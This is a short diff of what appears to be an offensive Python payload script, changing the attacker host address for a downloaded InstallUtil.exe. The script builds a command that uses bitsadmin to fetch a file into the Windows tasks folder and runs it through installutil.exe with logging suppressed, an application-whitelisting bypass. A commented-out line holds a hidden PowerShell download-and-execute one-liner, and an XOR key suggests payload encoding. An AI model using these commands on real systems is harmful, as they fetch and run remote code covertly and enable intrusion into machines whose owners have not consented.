@@ -1,5 +1,5 @@
 key = 0x6F
-url = "http://192.168.45.211/InstallUtil.exe"
+url = "http://192.168.45.189/InstallUtil.exe"
 
 p = f"cmd /c \"bitsadmin /Transfer job5 /download /priority FOREGROUND {url} c:\\windows\\tasks\\run.exe && C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\installutil.exe /logfile= /LogToConsole=false /U C:\\windows\\tasks\\run.exe\""
 #p = f"powershell -exec bypass -nop -w hidden -c iex((new-object system.net.webclient).downloadstring('{url}'))"
